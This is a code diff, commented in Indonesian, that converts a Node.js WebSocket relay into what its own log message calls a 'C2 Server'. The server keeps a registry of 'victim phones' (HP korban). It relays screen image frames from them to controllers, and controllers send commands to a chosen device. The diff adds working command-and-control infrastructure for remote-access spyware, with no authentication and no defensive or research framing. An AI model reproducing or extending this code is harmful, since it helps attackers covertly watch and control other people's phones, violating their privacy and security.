@@ -1,55 +1,85 @@
 const express = require('express');
 const http = require('http');
 const WebSocket = require('ws');
-const path = require('path');
 
 const app = express();
 const server = http.createServer(app);
 const wss = new WebSocket.Server({ server });
 
-app.use(express.static(path.join(__dirname, 'public')));
+// Menyimpan daftar HP korban
+let agents = new Map(); 
+// Menyimpan daftar App Controller yang buka
+let controllers = new Set(); 
 
-const rooms = new Map();
+function broadcastDeviceList() {
+    const list = Array.from(agents.entries()).map(([id, data]) => ({
+        id, name: data.name, model: data.model
+    }));
+    const msg = JSON.stringify({ type: 'device_list', devices: list });
+    controllers.forEach(c => {
+        if (c.readyState === WebSocket.OPEN) c.send(msg);
+    });
+}
 
 wss.on('connection', (ws, req) => {
     const url = new URL(req.url, 'http://localhost');
-    const roomId = url.searchParams.get('room');
-    const role = url.searchParams.get('role'); // 'agent' atau 'controller'
-
-    if (!roomId || !role) return ws.close();
-
-    if (!rooms.has(roomId)) {
-        rooms.set(roomId, { agent: null, controller: null });
-    }
-    const room = rooms.get(roomId);
+    const role = url.searchParams.get('role');
 
     if (role === 'agent') {
-        room.agent = ws;
-        console.log(`Agent masuk room: ${roomId}`);
-    } else if (role === 'controller') {
-        room.controller = ws;
-        console.log(`Controller masuk room: ${roomId}`);
-        if (room.agent && room.agent.readyState === WebSocket.OPEN) {
-            room.agent.send(JSON.stringify({ type: 'controller_ready' }));
-        }
+        ws.on('message', (message) => {
+            const text = message.toString();
+            if (text.startsWith('{')) {
+                try {
+                    const obj = JSON.parse(text);
+                    if (obj.type === 'register') {
+                        agents.set(obj.id, { ws, name: obj.name, model: obj.model });
+                        broadcastDeviceList();
+                        console.log(`Agent connected: ${obj.name} (${obj.id})`);
+                    }
+                } catch (e) {}
+            }
+            // Teruskan frame gambar / respon ke Controller
+            controllers.forEach(c => {
+                if (c.readyState === WebSocket.OPEN) c.send(message);
+            });
+        });
+
+        ws.on('close', () => {
+            for (let [id, data] of agents.entries()) {
+                if (data.ws === ws) {
+                    agents.delete(id);
+                    break;
+                }
+            }
+            broadcastDeviceList();
+        });
+    } 
+    
+    else if (role === 'controller') {
+        controllers.add(ws);
+        broadcastDeviceList(); // Kirim list saat controller baru connect
+
+        ws.on('message', (message) => {
+            // Kirim perintah dari Controller ke Agent
+            if (ws.targetAgentId && agents.has(ws.targetAgentId)) {
+                const agentWs = agents.get(ws.targetAgentId).ws;
+                if (agentWs.readyState === WebSocket.OPEN) agentWs.send(message);
+            }
+        });
+
+        // Controller milih mau kontrol HP yang mana
+        ws.on('message', (msg) => {
+            try {
+                const obj = JSON.parse(msg.toString());
+                if (obj.type === 'connect_to') {
+                    ws.targetAgentId = obj.id;
+                }
+            } catch(e) {}
+        });
+
+        ws.on('close', () => controllers.delete(ws));
     }
-
-    ws.on('message', (message) => {
-        if (role === 'agent' && room.controller && room.controller.readyState === WebSocket.OPEN) {
-            room.controller.send(message);
-        } else if (role === 'controller' && room.agent && room.agent.readyState === WebSocket.OPEN) {
-            room.agent.send(message);
-        }
-    });
-
-    ws.on('close', () => {
-        if (role === 'agent' && room.agent === ws) room.agent = null;
-        if (role === 'controller' && room.controller === ws) room.controller = null;
-        if (!room.agent && !room.controller) rooms.delete(roomId);
-    });
 });
 
 const PORT = process.env.PORT || 3000;
-server.listen(PORT, () => {
-    console.log(`Relay server jalan di port ${PORT}`);
-});
+server.listen(PORT, () => console.log(`C2 Server running on ${PORT}`));
